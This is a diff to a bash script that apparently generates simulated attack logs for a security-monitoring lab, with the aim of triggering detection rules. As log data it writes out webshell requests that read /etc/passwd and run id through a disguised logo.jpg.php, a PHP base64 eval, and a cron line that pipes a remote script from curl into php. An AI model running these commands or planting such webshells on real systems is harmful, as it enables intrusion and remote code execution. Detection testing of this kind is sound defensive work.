@@ -61,6 +61,16 @@ for ((i=0; i<COUNT/6; i++)); do
         "/wp-content/uploads/php2shell.php?c=cat+/etc/passwd" "200" "curl/7.88.1"
 done
 
+# Webshell tersamarkan (ekstensi ganda) -> 100057 & 100104
+for ((i=0; i<COUNT/8; i++)); do
+    inject_apache_access "$AGENTS_SHARED" "$DOMAIN" "$ATTACKER_IP" "GET" \
+        "/wp-content/uploads/logo.jpg.php?cmd=id" "200" "curl/7.88.1"
+done
+
+# Proses PHP interpreter pasca-eksploitasi -> 100059 (dan 100092)
+inject_soc_telemetry "$AGENTS_SHARED" \
+    'PROC pid=4310 ppid=4199 user=www-data comm=php args="php -r eval(base64_decode(cGF5bG9hZA))"'
+
 inject_syslog "13" "CROND" "[system] (www-data) CMD (/bin/bash -c 'curl -s http://10.0.0.120/p.php | php')"
 
 log_orch "scenario=PHP2SHELL phase=DONE files=2(php2shell.php,shell-cgi.php) attacker=${ATTACKER_IP}"
